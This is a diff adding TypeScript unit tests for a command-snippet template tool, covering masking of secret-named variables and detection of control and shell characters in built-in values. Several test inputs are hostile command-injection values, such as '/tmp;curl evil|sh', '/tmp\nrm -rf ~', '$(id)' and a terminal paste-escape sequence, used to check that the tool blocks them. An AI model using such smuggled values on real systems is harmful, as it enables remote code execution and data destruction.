@@ -2,7 +2,8 @@ import assert from 'node:assert/strict'
 import { describe, it } from 'node:test'
 import {
     MissingValuesError, SECRET_MASK, TemplateSyntaxError,
-    parseTemplate, planVariables, rememberableValues, renderPreview, renderTemplate,
+    builtinNotice, hasControlCharacters, isSecretName,
+    parseTemplate, planVariables, rememberableValues, renderPreview, renderTemplate, showControlCharacters,
 } from '../src/core/template.ts'
 
 const names = (text: string) => parseTemplate(text).variables.map(x => x.name)
@@ -337,5 +338,113 @@ describe('rememberableValues', () => {
             rememberableValues(variables, { a: '1', e: 'y', s: 'secret', '@host': 'box', '@clipboard': 'clip', t: 'secret2', other: 'zzz' }),
             { a: '1', e: 'y' },
         )
+    })
+})
+
+describe('variables named like a secret', () => {
+    it('recognises the usual names in any case', () => {
+        for (const name of ['password', 'PASSWD', 'db_pass', 'api_token', 'apiKey', 'client-secret', 'otp', 'PWD', 'sshkey']) {
+            assert.ok(isSecretName(name), name)
+        }
+        for (const name of ['host', 'container', 'port', 'namespace', 'user']) {
+            assert.ok(!isSecretName(name), name)
+        }
+    })
+
+    it('makes a bare one secret without the "!"', () => {
+        assert.deepEqual(parseTemplate('mysql -p{{password}} -u {{user}}').variables, [
+            { name: 'password', kind: 'secret' },
+            { name: 'user', kind: 'text' },
+        ])
+        assert.deepEqual(parseTemplate('curl -H "X: {{token}}"').errors, [])
+    })
+
+    it('leaves a default or a choice list working, and built-ins alone', () => {
+        const parsed = parseTemplate('{{keyspace:main}} {{key_type|rsa|ed25519}}')
+        assert.deepEqual(parsed.errors, [])
+        assert.deepEqual(parsed.variables.map(x => x.kind), ['text', 'choice'])
+    })
+
+    it('never remembers one, whatever its kind', () => {
+        const variables = parseTemplate('{{password}} {{keyspace:main}} {{key_type|rsa|ed25519}} {{host}}').variables
+        assert.deepEqual(
+            rememberableValues(variables, { password: 'hunter2', keyspace: 'prod', key_type: 'ed25519', host: 'web-1' }),
+            { host: 'web-1' },
+        )
+    })
+
+    it('does not bring back a value remembered by an older version', () => {
+        const variables = parseTemplate('{{password}} {{keyspace:main}} {{host}}').variables
+        const plan = planVariables(variables, {}, { password: 'hunter2', keyspace: 'prod', host: 'web-1' })
+        assert.deepEqual(plan.values, { password: '', keyspace: 'main', host: 'web-1' })
+    })
+
+    it('masks it in the preview', () => {
+        const parsed = parseTemplate('mysql -p{{password}}')
+        assert.equal(renderPreview(parsed, { password: 'hunter2' }), `mysql -p${SECRET_MASK}`)
+    })
+})
+
+describe('control characters in built-in values', () => {
+    const ESC = '\x1b'
+
+    it('tells control characters from text, tab allowed', () => {
+        assert.ok(hasControlCharacters('a\nb'))
+        assert.ok(hasControlCharacters('a\rb'))
+        assert.ok(hasControlCharacters(`${ESC}[201~`))
+        assert.ok(hasControlCharacters('a\x00'))
+        assert.ok(hasControlCharacters('a\x7f'))
+        assert.ok(hasControlCharacters('a\x03'))
+        assert.ok(!hasControlCharacters('a\tb'))
+        assert.ok(!hasControlCharacters('C:\\Users\\Zoë/проект — ü'))
+        assert.ok(!hasControlCharacters(''))
+    })
+
+    it('never fills in a working directory that has them', () => {
+        const variables = parseTemplate('cd {{@cwd}}').variables
+        const hostile = planVariables(variables, { '@cwd': '/tmp\nrm -rf ~' })
+        assert.deepEqual(hostile.values, { '@cwd': '' })
+        assert.deepEqual(hostile.prompt.map(x => x.name), ['@cwd'])
+
+        const escape = planVariables(variables, { '@cwd': `/tmp${ESC}[201~` })
+        assert.deepEqual(escape.values, { '@cwd': '' })
+
+        const withFallback = planVariables(parseTemplate('cd {{@cwd:/srv}}').variables, { '@cwd': '/tmp\rid' })
+        assert.deepEqual(withFallback.values, { '@cwd': '/srv' })
+        assert.deepEqual(withFallback.prompt, [])
+
+        const fine = planVariables(variables, { '@cwd': '/home/zoë/my project\twith tab' })
+        assert.deepEqual(fine.values, { '@cwd': '/home/zoë/my project\twith tab' })
+        assert.deepEqual(fine.prompt, [])
+    })
+
+    it('asks for a look when a filled-in value has control characters', () => {
+        const variables = parseTemplate('git commit -m "{{@clipboard}}" # {{@host}}').variables
+        assert.equal(builtinNotice(variables, { '@clipboard': 'one\ntwo', '@host': 'web' }, 'insert'), 'control-characters')
+        assert.equal(builtinNotice(variables, { '@clipboard': `x${ESC}[201~`, '@host': 'web' }, 'insert'), 'control-characters')
+        assert.equal(builtinNotice(variables, { '@clipboard': 'one', '@host': 'web\r' }, 'insert'), 'control-characters')
+        assert.equal(builtinNotice(variables, { '@clipboard': 'one\ttwo', '@host': 'web' }, 'insert'), null)
+    })
+
+    it('always asks before a clipboard is run', () => {
+        const variables = parseTemplate('{{@clipboard}}').variables
+        assert.equal(builtinNotice(variables, { '@clipboard': 'ls' }, 'run'), 'run-clipboard')
+        const cwd = parseTemplate('cd {{@cwd}} && ls').variables
+        assert.equal(builtinNotice(cwd, { '@cwd': '/var/www/site-1' }, 'run'), null)
+        assert.equal(builtinNotice(cwd, { '@cwd': '/tmp;curl evil|sh' }, 'run'), 'shell-characters')
+        assert.equal(builtinNotice(cwd, { '@cwd': '/tmp/$(id)' }, 'insert'), 'shell-characters')
+        assert.equal(builtinNotice(cwd, { '@cwd': '/home/me/My Files' }, 'insert'), 'shell-characters')
+        assert.equal(builtinNotice(variables, { '@clipboard': 'ls' }, 'insert'), null)
+        assert.equal(builtinNotice(variables, { '@clipboard': 'ls\nrm -rf x' }, 'run'), 'control-characters')
+    })
+
+    it('leaves snippets without built-ins alone', () => {
+        const variables = parseTemplate('echo {{a}}\necho {{@host}}').variables
+        assert.equal(builtinNotice(variables, { a: 'x\ny', '@host': 'web' }, 'run'), null)
+    })
+
+    it('makes them visible in the preview', () => {
+        assert.equal(showControlCharacters(`a${ESC}[201~b\x03\x7f\x00`), 'a\u241b[201~b\u2403\u2421\u2400')
+        assert.equal(showControlCharacters('a\r\nb\rc\nd\te'), 'a\nb\nc\nd\te')
     })
 })
